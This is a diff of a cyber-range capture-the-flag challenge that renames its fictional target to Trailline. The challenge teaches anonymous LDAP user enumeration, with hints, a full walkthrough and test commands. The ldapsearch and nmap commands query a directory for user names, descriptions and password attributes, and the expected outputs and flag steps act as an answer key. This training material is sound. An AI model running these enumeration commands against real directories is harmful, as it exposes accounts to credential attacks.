@@ -54,17 +54,17 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: Enumerate user accounts through FinanceCorp's LDAP service to identify potential targets for credential attacks.
+description: Enumerate user accounts through Trailline's LDAP service to identify potential targets for credential attacks.
 scenario: |
-  Your enumeration of FinanceCorp's Active Directory structure has provided base DN 
+  Your enumeration of Trailline's Active Directory structure has provided base DN 
   information. James Mitchell is particularly concerned about user enumeration, as this 
   can aid credential attacks and social engineering attempts.
   
   User enumeration through LDAP provides attackers with a list of valid usernames, 
-  which is the first step in many credential-based attacks. FinanceCorp needs to 
+  which is the first step in many credential-based attacks. Trailline needs to 
   understand the scope of this information disclosure.
   
-  Your objective: Enumerate user accounts on FinanceCorp's Active Directory using 
+  Your objective: Enumerate user accounts on Trailline's Active Directory using 
   anonymous LDAP access. Document all discovered usernames, as this information will 
   be valuable for subsequent credential testing phases.
 
@@ -106,7 +106,7 @@ hints:
       Users are typically organized under an **Organizational Unit (OU)**:
 
       ```
-      dc=financecorp,dc=local          (Base DN)
+      dc=trailline,dc=local          (Base DN)
         ou=Users                        (User container)
           cn=James Mitchell             (User entry)
           cn=Sarah Chen                 (User entry)
@@ -180,7 +180,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         -s sub \
         "(objectClass=person)"
       ```
@@ -193,12 +193,12 @@ hints:
       ```bash
       # Only return cn and uid
       ldapsearch -x -H ldap://<target> \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)" cn uid
 
       # Only return DNs (no attributes)
       ldapsearch -x -H ldap://<target> \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)" dn
       ```
 
@@ -208,7 +208,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)" cn uid
       ```
 
@@ -223,7 +223,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" objectClass
       ```
 
@@ -238,17 +238,17 @@ hints:
       ```bash
       # OpenLDAP typically uses inetOrgPerson or posixAccount
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=inetOrgPerson)" cn uid
 
       # POSIX accounts (Linux/UNIX users)
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=posixAccount)" cn uid uidNumber
 
       # Generic person filter
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)" cn
       ```
 
@@ -258,7 +258,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "ou=Users,dc=financecorp,dc=local" \
+        -b "ou=Users,dc=trailline,dc=local" \
         "(objectClass=*)" cn uid
       ```
 
@@ -269,17 +269,17 @@ hints:
       ```bash
       # Entries with email addresses
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(mail=*)" cn mail
 
       # Entries with descriptions (often contain sensitive info)
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(description=*)" cn description
 
       # Entries with passwords set
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(userPassword=*)" cn
       ```
 
@@ -287,7 +287,7 @@ hints:
 
       ```bash
       nmap -p 389 --script ldap-search \
-        --script-args 'ldap.base="dc=financecorp,dc=local"' <target>
+        --script-args 'ldap.base="dc=trailline,dc=local"' <target>
       ```
 
       The `ldap-search` script performs a basic LDAP search and returns
@@ -310,13 +310,13 @@ hints:
       ldapsearch -x -H ldap://<target> -b "" -s base namingContexts
       ```
 
-      Note the Base DN (e.g., `dc=financecorp,dc=local`).
+      Note the Base DN (e.g., `dc=trailline,dc=local`).
 
       ### Step 3: Enumerate Top-Level Structure
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" -s one dn
+        -b "dc=trailline,dc=local" -s one dn
       ```
 
       This shows the top-level OUs and containers. Look for OUs named
@@ -326,7 +326,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)" cn uid description
       ```
 
@@ -334,7 +334,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=posixAccount)" cn uid uidNumber gidNumber homeDirectory
       ```
 
@@ -342,7 +342,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=person)(objectClass=posixAccount))"
       ```
 
@@ -352,7 +352,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)" cn uid description userPassword
       ```
 
@@ -369,7 +369,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" | grep -i "OCR{"
       ```
 
@@ -388,7 +388,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=person)"
       ```
 
@@ -396,7 +396,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=posixAccount)" cn uid uidNumber gidNumber homeDirectory loginShell
       ```
 
@@ -404,7 +404,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=inetOrgPerson)" cn uid mail description
       ```
 
@@ -412,7 +412,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=person)(objectClass=posixAccount)(objectClass=inetOrgPerson))" \
         cn uid mail description
       ```
@@ -421,7 +421,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=posixAccount)" uid \
         | grep "^uid:" | awk '{print $2}'
       ```
@@ -430,7 +430,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" | grep -i "OCR{"
       ```
 
@@ -438,7 +438,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(description=*)" dn description
       ```
 
@@ -446,7 +446,7 @@ hints:
 
       ```bash
       nmap -p 389 --script ldap-search \
-        --script-args 'ldap.base="dc=financecorp,dc=local"' <target>
+        --script-args 'ldap.base="dc=trailline,dc=local"' <target>
       ```
 
   - id: 6
@@ -470,35 +470,35 @@ hints:
 
       ```
       dn:
-      namingContexts: dc=financecorp,dc=local
+      namingContexts: dc=trailline,dc=local
       ```
 
       ### Step 3: List Top-Level Structure
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" -s one dn
+        -b "dc=trailline,dc=local" -s one dn
       ```
 
       **Expected output:**
 
       ```
-      dn: ou=Users,dc=financecorp,dc=local
-      dn: ou=Groups,dc=financecorp,dc=local
+      dn: ou=Users,dc=trailline,dc=local
+      dn: ou=Groups,dc=trailline,dc=local
       ```
 
       ### Step 4: Enumerate All Users
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=person)(objectClass=posixAccount))"
       ```
 
       **Expected output shows user entries like:**
 
       ```
-      dn: cn=James Mitchell,ou=Users,dc=financecorp,dc=local
+      dn: cn=James Mitchell,ou=Users,dc=trailline,dc=local
       objectClass: inetOrgPerson
       objectClass: posixAccount
       cn: James Mitchell
@@ -508,7 +508,7 @@ hints:
       homeDirectory: /home/jmitchell
       description: Security Director
 
-      dn: cn=Sarah Chen,ou=Users,dc=financecorp,dc=local
+      dn: cn=Sarah Chen,ou=Users,dc=trailline,dc=local
       objectClass: inetOrgPerson
       objectClass: posixAccount
       cn: Sarah Chen
@@ -522,7 +522,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" | grep -i "OCR{"
       ```
 
@@ -565,9 +565,9 @@ test:
       expect: "open"
 
     - name: "Enumerate users via anonymous LDAP bind"
-      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' '(objectClass=posixAccount)' uid 2>&1 | grep '^uid:'"
+      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' '(objectClass=posixAccount)' uid 2>&1 | grep '^uid:'"
       expect: "jmitchell"
 
     - name: "LDAP search for flag"
-      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{')"
+      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{')"
       expect: "OCR{"
